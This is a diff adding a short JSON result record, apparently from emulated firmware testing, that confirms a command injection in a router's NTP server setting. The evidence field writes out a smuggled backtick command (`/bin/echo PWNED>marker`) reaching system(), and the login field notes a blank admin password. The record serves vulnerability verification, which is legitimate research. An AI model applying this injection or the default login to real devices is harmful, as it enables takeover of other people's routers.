@@ -1,0 +1,14 @@
+[dir615c2] runtime=chroot+qemu-mips scenario=ntp_server_command_injection
+{
+  "scenario": "ntp_server_command_injection",
+  "function": "sub_411EC4",
+  "passed": true,
+  "status": "command-execution-confirmed",
+  "http": 200,
+  "marker": "/tmp/d615_ntp_marker",
+  "marker_exists": true,
+  "exit_code_after": -11,
+  "evidence": "backtick substitution `/bin/echo PWNED>marker` via ntp_server -> system; marker created",
+  "login": "admin/blank base64 frontend fields",
+  "note": "qemu exits -11 after the response; marker is the command-exec evidence"
+}
